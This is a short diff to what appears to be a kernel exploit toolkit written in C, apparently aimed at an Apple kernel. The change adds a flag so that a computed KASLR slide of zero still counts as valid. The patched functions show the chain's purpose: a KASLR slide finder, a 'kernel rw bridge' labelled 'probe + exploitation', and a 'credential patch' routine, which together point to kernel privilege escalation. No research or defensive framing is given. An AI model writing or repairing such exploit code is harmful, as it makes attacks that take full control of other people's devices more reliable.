@@ -31950,6 +31950,7 @@ static void r516_kaslr_scan(void) {
 
 static uint64_t g_kaslr_slide = 0;
 static uint64_t g_kernel_base = 0;
+static int g_kaslr_computed = 0;
 
 static void r560_kaslr_slide_compute(void) {
     rlog("=== Round 560: KASLR Slide Computer ===\n");
@@ -32222,6 +32223,7 @@ static void r560_kaslr_slide_compute(void) {
     rlog("\n--- KASLR Slide Results ---\n");
     if (n_candidates > 0 && candidates[0].hits > 0) {
         g_kaslr_slide = candidates[0].slide;
+        g_kaslr_computed = 1;
         g_kernel_base = TEXT_BASE + g_kaslr_slide;
         rlog("  KASLR slide: 0x%llx\n", g_kaslr_slide);
         rlog("  Kernel __TEXT base (slid): 0x%llx\n", g_kernel_base);
@@ -32268,10 +32270,10 @@ static void r561_kernel_rw_bridge(void) {
     rlog("Strategy: multi-technique probe + exploitation\n\n");
 
     /* Ensure KASLR slide is computed */
-    if (g_kaslr_slide == 0) {
+    if (!g_kaslr_computed) {
         rlog("--- Computing KASLR slide first (Round 560) ---\n");
         r560_kaslr_slide_compute();
-        if (g_kaslr_slide == 0) {
+        if (!g_kaslr_computed) {
             rlog("FAILED: Could not compute KASLR slide\n");
             return;
         }
@@ -35122,11 +35124,11 @@ void r520_credential_patch(void) {
 
     /* Phase 0: Compute KASLR slide if not already done */
     rlog("--- Phase 0: KASLR Slide ---\n");
-    if (g_kaslr_slide == 0) {
+    if (!g_kaslr_computed) {
         rlog("No slide computed yet — running Round 560 inline...\n");
         r560_kaslr_slide_compute();
     }
-    if (g_kaslr_slide == 0) {
+    if (!g_kaslr_computed) {
         rlog("FAILED: Could not compute KASLR slide.\n");
         rlog("Cannot proceed without kernel base address.\n");
         rlog("\n=== Round 520 complete (FAILED — no slide) ===\n");
